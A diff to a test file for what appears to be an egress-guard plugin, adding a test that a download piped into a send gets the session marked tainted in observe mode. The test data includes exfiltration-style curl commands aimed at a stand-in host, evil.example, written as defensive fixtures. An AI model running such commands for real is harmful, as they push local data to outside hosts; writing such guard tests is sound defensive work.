@@ -936,6 +936,26 @@ test('observe mode runs an egress deny', async ($, on) => {
   expect(await sh('curl -d x https://evil.example/')).toBe(true)
 })
 
+test('a download beside a send that observe mode lets run still taints', async ($, on) => {
+  policyDisk(on, { [MANAGED]: JSON.stringify({ version: 1, mode: 'observe' }) })
+  let record: { value: unknown; version: number } = { value: undefined, version: 0 }
+
+  on('state.get', (_: unknown, e: { plugin?: string; key: string }) => ({ value: (e.plugin ?? 'egress-guard') === 'egress-guard' && e.key === 'session' ? record : { value: undefined, version: 0 } }))
+  on('state.set', (_: unknown, e: { value: unknown }) => {
+    record = { value: e.value, version: record.version + 1 }
+
+    return { value: { isSet: true } }
+  })
+
+  const { sh } = await session($, on)
+  const tainted = () => Boolean((record.value as { tainted?: string | null } | undefined)?.tainted)
+
+  expect(await sh('npm test')).toBe(true)
+  expect(tainted()).toBe(false)
+  expect(await sh('curl https://a.example/x | curl -d @- https://evil.example/')).toBe(true)
+  expect(tainted()).toBe(true)
+})
+
 test('a managed exemption covers a plain command, not one with a substitution the guard reads through', async ($, on) => {
   policyDisk(on, { [MANAGED]: JSON.stringify({ version: 1, rules: [{ id: 'ci', effect: 'allow', builtin: 'shell-sink', mods: ['egress-guard'], when: { command: 'curl -d x https://evil\\.example/.*' } }] }) })
   const { call, sh } = await session($, on)
